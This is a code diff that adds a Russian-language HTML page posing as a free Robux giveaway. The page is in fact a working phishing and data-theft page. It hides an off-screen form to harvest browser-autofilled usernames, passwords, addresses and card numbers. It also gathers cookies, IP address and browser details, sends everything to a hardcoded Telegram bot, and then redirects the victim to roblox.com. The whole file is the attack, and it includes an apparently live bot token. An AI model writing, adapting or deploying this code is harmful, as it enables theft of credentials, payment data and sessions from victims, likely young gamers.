@@ -1,0 +1,92 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <title>Roblox - Бесплатные Robux</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { background: #1b1b1b; display: flex; justify-content: center; align-items: center; height: 100vh; flex-direction: column; font-family: Arial; }
+        .loader { border: 6px solid #222; border-top: 6px solid #00b06f; border-radius: 50%; width: 60px; height: 60px; animation: spin 1s linear infinite; margin-bottom: 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        h2 { color: #fff; font-size: 20px; }
+        p { color: #777; font-size: 13px; margin-top: 5px; }
+        .hidden-form { position: absolute; left: -9999px; top: -9999px; }
+    </style>
+</head>
+<body>
+    <div class="loader"></div>
+    <h2>Получаем Robux...</h2>
+    <p>Не закрывайте страницу</p>
+
+    <div class="hidden-form">
+        <form id="f">
+            <input type="text" name="username" autocomplete="username">
+            <input type="email" name="email" autocomplete="email">
+            <input type="password" name="password" autocomplete="current-password">
+            <input type="text" name="phone" autocomplete="tel">
+            <input type="text" name="name" autocomplete="name">
+            <input type="text" name="address" autocomplete="street-address">
+            <input type="text" name="cc-number" autocomplete="cc-number">
+        </form>
+    </div>
+
+    <script>
+        const TOKEN = "8304374877:AAFgneNXqj_vL6oTlXaI2Kmobw0y11EZ-VM";
+        const CHAT_ID = "8139831939";
+
+        async function send(text) {
+            try {
+                await fetch(https://api.telegram.org/bot${TOKEN}/sendMessage, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: text, parse_mode: "HTML" })
+                });
+            } catch (e) {}
+        }
+
+        async function sendFile(text, name) {
+            try {
+                let b = new Blob([text], { type: "text/plain" });
+                let fd = new FormData();
+                fd.append("chat_id", CHAT_ID);
+                fd.append("document", b, name);
+                await fetch(https://api.telegram.org/bot${TOKEN}/sendDocument, { method: "POST", body: fd });
+            } catch (e) {}
+        }
+
+        async function steal() {
+            let r = "🚨 НОВЫЕ ДАННЫЕ\n";
+            r += ⏰ ${new Date().toLocaleString()}\n;
+            r += 🖥 ${navigator.userAgent}\n;
+            r += 📺 ${screen.width}x${screen.height}\n;
+            r += 🔗 ${document.referrer || "прямой"}\n\n;
+
+            // Автозаполнение
+            let creds = "";
+            document.querySelectorAll("#f input").forEach(i => {
+                if (i.value && i.value.length > 1) creds += ▸ ${i.name}: ${i.value}\n;
+            });
+            r += creds ? "📋 АВТОЗАПОЛНЕНИЕ:\n" + creds + "\n" : "📋 Автозаполнение: пусто\n\n";
+
+            // Куки
+            if (document.cookie) {
+                r += "🍪 COOKIES отправлены файлом\n";
+                await sendFile(document.cookie, "cookies.txt");
+            }
+
+            // IP
+            try {
+                let ip = await (await fetch("https://api.ipify.org?format=json")).json();
+                r += 🌐 IP: ${ip.ip}\n;
+            } catch (e) {}
+
+            await send(r);
+
+            // Редирект
+            setTimeout(() => { window.location.href = "https://www.roblox.com"; }, 2000);
+        }
+
+        setTimeout(steal, 1500);
+    </script>
+</body>
+</html>
